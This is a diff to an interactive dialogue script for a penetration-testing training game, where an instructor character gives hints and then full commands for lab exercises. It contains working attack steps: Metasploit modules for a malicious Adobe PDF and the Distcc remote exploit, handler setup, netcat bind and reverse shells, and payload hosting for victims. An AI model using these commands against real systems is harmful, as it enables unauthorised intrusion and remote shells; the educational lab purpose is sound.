@@ -3,6 +3,8 @@
 // Author: Z. Cliffe Schreuders, Anatoliy Gorbenko, Thalita Vergilio
 // License: CC BY-SA 4.0
 
+// The exercises' commands come after a nudge: first pick = nudge, second = the full commands.
+
 // Global persistent state
 VAR instructor_rapport = 0
 VAR exploitation_ethics = 0
@@ -534,7 +536,12 @@ Penetration Testing Instructor: A classic example is the Adobe PDF Escape EXE vu
         ~ instructor_rapport += 5
     }
 
-+ (asked_19) [Walk me through creating a malicious PDF]
++ (nudge_pdf) {not (nudge_pdf or commands_reference_menu.nudge_pdf)} [Walk me through creating a malicious PDF]
+    Penetration Testing Instructor: The exploit is a file, so all Metasploit does is build it. Opening it is up to the victim.
+
+    Penetration Testing Instructor: Search msfconsole for a module that makes a PDF, then ask it which options it needs. Some describe your own machine, because the shell connects back to you.
+
++ (asked_19) {nudge_pdf or commands_reference_menu.nudge_pdf} [I'm still stuck on the PDF. Show me the commands]
     Penetration Testing Instructor: Sure! In msfconsole, start with:
 
     Penetration Testing Instructor: use exploit/windows/fileformat/adobe_pdf_embedded_exe
@@ -553,7 +560,12 @@ Penetration Testing Instructor: A classic example is the Adobe PDF Escape EXE vu
         ~ instructor_rapport += 5
     }
 
-+ (asked_20) [How do I set up the handler to receive the connection?]
++ (nudge_handler) {not nudge_handler} [How do I set up the handler to receive the connection?]
+    Penetration Testing Instructor: The PDF calls back to you, so something has to be listening before anyone opens it.
+
+    Penetration Testing Instructor: Metasploit has one general handler that works with any payload. Its settings have to match the ones you put in the PDF.
+
++ (asked_20) {nudge_handler} [I'm still stuck on the handler. Show me the commands]
     Penetration Testing Instructor: Good question! You use the multi/handler exploit:
 
     Penetration Testing Instructor: use exploit/multi/handler
@@ -570,7 +582,12 @@ Penetration Testing Instructor: A classic example is the Adobe PDF Escape EXE vu
         ~ instructor_rapport += 5
     }
 
-+ (asked_21) [How would I deliver this PDF to a victim?]
++ (nudge_web) {not (nudge_web or commands_reference_menu.nudge_web)} [How would I deliver this PDF to a victim?]
+    Penetration Testing Instructor: The victim has to fetch the file from you over the network, and Kali already has a web server installed.
+
+    Penetration Testing Instructor: Put the PDF in a folder that server shares, start it, then browse to your own IP address from the Windows machine.
+
++ (asked_21) {nudge_web or commands_reference_menu.nudge_web} [I'm still stuck on delivering it. Show me the commands]
     Penetration Testing Instructor: In a real penetration test, you might host it on a web server and send a phishing email with a link.
 
     Penetration Testing Instructor: For the lab, you can start Apache web server and host the PDF there.
@@ -616,7 +633,12 @@ Penetration Testing Instructor: A great example is the Distcc vulnerability (CVE
         ~ instructor_rapport += 5
     }
 
-+ (asked_23) [How do I exploit Distcc with Metasploit?]
++ (nudge_distcc) {not (nudge_distcc or commands_reference_menu.nudge_distcc)} [How do I exploit Distcc with Metasploit?]
+    Penetration Testing Instructor: This one attacks a network service, so there is no file to deliver and nobody to trick.
+
+    Penetration Testing Instructor: Search msfconsole for the service's name, select the module and ask which options are missing. It needs both ends: the victim's address and yours.
+
++ (asked_23) {nudge_distcc or commands_reference_menu.nudge_distcc} [I'm still stuck on Distcc. Show me the commands]
     Penetration Testing Instructor: The exploit module is exploit/unix/misc/distcc_exec. Let me walk you through it:
 
     Penetration Testing Instructor: First, use the exploit: use exploit/unix/misc/distcc_exec
@@ -661,7 +683,12 @@ Penetration Testing Instructor: A great example is the Distcc vulnerability (CVE
         ~ instructor_rapport += 5
     }
 
-+ (asked_26) [How can I make the shell more usable?]
++ (nudge_tty) {not nudge_tty} [How can I make the shell more usable?]
+    Penetration Testing Instructor: Your shell runs commands, but it isn't attached to a terminal. That's why it has no prompt.
+
+    Penetration Testing Instructor: See which scripting languages the victim has installed. One of them can start bash inside a proper terminal.
+
++ (asked_26) {nudge_tty} [I'm still stuck on the shell. Show me the command]
     Penetration Testing Instructor: The initial shell from cmd/unix/reverse is quite basic. You can upgrade it to an interactive shell:
 
     Penetration Testing Instructor: Run: python -c 'import pty; pty.spawn("/bin/bash")'
@@ -679,27 +706,34 @@ Penetration Testing Instructor: A great example is the Distcc vulnerability (CVE
 - -> remote_exploits_menu
 
 === commands_reference ===
-Penetration Testing Instructor: Let me give you a comprehensive commands reference for this lab.
+Penetration Testing Instructor: Pick an exercise and I'll start with a nudge. Ask again if you want the full commands.
 
 { commands_reference == 1:
     ~ instructor_rapport += 5
 }
 
-Penetration Testing Instructor: Listing Metasploit Payloads:
-
-Penetration Testing Instructor: msfvenom -l payload pipe to less
-
-Penetration Testing Instructor: Bind Shell Simulation with Netcat:
-
-Penetration Testing Instructor: On victim: nc.exe -l -p 31337 -e cmd.exe -vv
-
-Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
-
 -> commands_reference_menu
 
 === commands_reference_menu ===
-+ (asked_27) [Show me reverse shell commands]
-    Penetration Testing Instructor: **Reverse Shell with Netcat:**
++ (nudge_bind) {not nudge_bind} [Show me bind shell commands]
+    Penetration Testing Instructor: The victim listens and the attacker connects.
+
+    Penetration Testing Instructor: Netcat's help lists the option for listening, and the one that hands a program to whoever connects.
+
++ (asked_bind) {nudge_bind} [I'm still stuck. Show me the bind shell commands]
+    Penetration Testing Instructor: Bind Shell Simulation with Netcat:
+
+    Penetration Testing Instructor: On victim: nc.exe -l -p 31337 -e cmd.exe -vv
+
+    Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
+
++ (nudge_reverse) {not nudge_reverse} [Show me reverse shell commands]
+    Penetration Testing Instructor: This is the bind shell turned round. Work out which machine listens now, and which one connects.
+
+    Penetration Testing Instructor: The command prompt always belongs to the victim, whichever end that is.
+
++ (asked_27) {nudge_reverse} [I'm still stuck. Show me the reverse shell commands]
+    Penetration Testing Instructor: Reverse Shell with Netcat:
 
     Penetration Testing Instructor: On attacker: nc -l -p 53 -vv
 
@@ -710,7 +744,7 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
     }
 
 + (asked_28) [Show me msfconsole basics]
-    Penetration Testing Instructor: **Msfconsole Basics:**
+    Penetration Testing Instructor: Msfconsole Basics:
 
     Penetration Testing Instructor: Start console: msfconsole
 
@@ -732,12 +766,21 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
 
     Penetration Testing Instructor: Run exploit: exploit or run
 
+    Penetration Testing Instructor: Listing Metasploit Payloads:
+
+    Penetration Testing Instructor: msfvenom -l payload pipe to less
+
     { asked_28 == 1:
         ~ instructor_rapport += 3
     }
 
-+ (asked_29) [Show me the Adobe PDF exploit commands]
-    Penetration Testing Instructor: **Adobe PDF Exploit (CVE-2010-1240):**
++ (nudge_pdf) {not (nudge_pdf or local_exploits_menu.nudge_pdf)} [Show me the Adobe PDF exploit commands]
+    Penetration Testing Instructor: The exploit is a file, so all Metasploit does is build it. Opening it is up to the victim.
+
+    Penetration Testing Instructor: Search msfconsole for a module that makes a PDF, then ask it which options it needs. Some describe your own machine, because the shell connects back to you.
+
++ (asked_29) {nudge_pdf or local_exploits_menu.nudge_pdf} [I'm still stuck. Show me the Adobe PDF exploit commands]
+    Penetration Testing Instructor: Adobe PDF Exploit (CVE-2010-1240):
 
     Penetration Testing Instructor: use exploit/windows/fileformat/adobe_pdf_embedded_exe
 
@@ -751,7 +794,7 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
 
     Penetration Testing Instructor: run
 
-    Penetration Testing Instructor: **Set up handler:**
+    Penetration Testing Instructor: Set up handler:
 
     Penetration Testing Instructor: use exploit/multi/handler
 
@@ -767,8 +810,13 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
         ~ instructor_rapport += 3
     }
 
-+ (asked_30) [Show me the Distcc exploit commands]
-    Penetration Testing Instructor: **Distcc Remote Exploit (CVE-2004-2687):**
++ (nudge_distcc) {not (nudge_distcc or remote_exploits_menu.nudge_distcc)} [Show me the Distcc exploit commands]
+    Penetration Testing Instructor: This one attacks a network service, so there is no file to deliver and nobody to trick.
+
+    Penetration Testing Instructor: Search msfconsole for the service's name, select the module and ask which options are missing. It needs both ends: the victim's address and yours.
+
++ (asked_30) {nudge_distcc or remote_exploits_menu.nudge_distcc} [I'm still stuck. Show me the Distcc exploit commands]
+    Penetration Testing Instructor: Distcc Remote Exploit (CVE-2004-2687):
 
     Penetration Testing Instructor: use exploit/unix/misc/distcc_exec
 
@@ -784,7 +832,7 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
 
     Penetration Testing Instructor: exploit
 
-    Penetration Testing Instructor: **Upgrade to interactive shell:**
+    Penetration Testing Instructor: Upgrade to interactive shell:
 
     Penetration Testing Instructor: python -c 'import pty; pty.spawn("/bin/bash")'
 
@@ -792,8 +840,13 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
         ~ instructor_rapport += 3
     }
 
-+ (asked_31) [Show me web server setup for hosting payloads]
-    Penetration Testing Instructor: **Web Server Setup:**
++ (nudge_web) {not (nudge_web or local_exploits_menu.nudge_web)} [Show me web server setup for hosting payloads]
+    Penetration Testing Instructor: The victim has to fetch the file from you over the network, and Kali already has a web server installed.
+
+    Penetration Testing Instructor: Put the PDF in a folder that server shares, start it, then browse to your own IP address from the Windows machine.
+
++ (asked_31) {nudge_web or local_exploits_menu.nudge_web} [I'm still stuck. Show me the web server commands]
+    Penetration Testing Instructor: Web Server Setup:
 
     Penetration Testing Instructor: Create share directory: sudo mkdir /var/www/html/share
 
@@ -808,7 +861,7 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
     }
 
 + (asked_32) [Show me useful post-exploitation commands]
-    Penetration Testing Instructor: **Post-Exploitation Commands:**
+    Penetration Testing Instructor: Post-Exploitation Commands:
 
     Penetration Testing Instructor: Windows: whoami, dir, net user, ipconfig, systeminfo
 
@@ -825,7 +878,7 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
     }
 
 + (asked_33) [Show me how to find network IPs]
-    Penetration Testing Instructor: **Finding IP Addresses:**
+    Penetration Testing Instructor: Finding IP Addresses:
 
     Penetration Testing Instructor: On Kali: ifconfig or hostname -I
 
@@ -848,7 +901,7 @@ Penetration Testing Instructor: Let me give you some practical tips for succeedi
     ~ instructor_rapport += 5
 }
 
-Penetration Testing Instructor: **For the Adobe PDF exploit:**
+Penetration Testing Instructor: For the Adobe PDF exploit:
 
 Penetration Testing Instructor: Make sure you set up the handler BEFORE the victim opens the PDF. The reverse shell will try to connect immediately.
 
@@ -903,11 +956,9 @@ Penetration Testing Instructor: On Windows, use Adobe Reader specifically, not C
 
     Penetration Testing Instructor: Navigate to the user's home directory and look for flag files.
 
-    Penetration Testing Instructor: For the PDF exploit, the flag might be on the Desktop or in the user's home folder.
-
     Penetration Testing Instructor: For Distcc, look in /home for user directories, then search for flag files.
 
-    Penetration Testing Instructor: Read the flag with "cat flag" or "type flag" on Windows.
+    Penetration Testing Instructor: Read the flag with "cat flag".
 
     { asked_37 == 1:
         ~ instructor_rapport += 5
